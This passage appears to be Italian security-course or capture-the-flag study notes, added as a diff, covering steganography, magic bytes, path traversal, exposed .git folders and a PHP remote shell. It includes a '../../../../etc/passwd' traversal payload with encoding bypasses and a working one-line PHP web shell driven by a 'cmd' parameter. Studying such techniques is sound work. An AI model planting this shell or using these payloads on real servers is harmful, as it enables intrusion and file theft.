@@ -1,0 +1,46 @@
+================================================================================
+STEGANOGRAFIA E FORENSICS
+================================================================================
+
+1. CONCETTO
+--------------------------------------------------------------------------------
+  Nascondere un dato invece di crittarlo.
+  Il messaggio è nascosto dentro altro contenuto (testo, immagine, file).
+
+
+2. STRUMENTI
+--------------------------------------------------------------------------------
+  HexEd.it  → utile con file corrotti, analisi hex
+  Magic bytes → identificano tipo file (PNG, JPEG, ZIP, ecc.)
+
+
+3. PATH TRAVERSAL
+--------------------------------------------------------------------------------
+  Path assoluti:  iniziano con / dalla root (es. /etc/passwd)
+  Path relativi:  dalla directory corrente
+
+  Attacco classico:
+    ../../../../etc/passwd  → torna alla root e legge /etc/passwd
+
+  Bypass se / e . sono filtrati:
+    - Codifica UTF-8 (JS non legge UTF-8 ma il server sì)
+    - URL encoding, double encoding
+
+
+4. GIT EXPOSURE
+--------------------------------------------------------------------------------
+  Esercizio: sito vuoto → robots.txt → cartella .git esposta
+  Ogni repo .git ha file HEAD con riferimento alle commit.
+  Tool: git-dumper per scaricare repository esposto.
+
+
+5. REMOTE SHELL (PHP)
+--------------------------------------------------------------------------------
+    <?php
+    $cmd = $_GET['cmd'];
+    system($cmd);
+    ?>
+
+  Uso con Burp Suite:
+    - Modifica richiesta GET aggiungendo ?cmd=ls
+    - Path traversal: cmd=cat ../../../../flag.txt
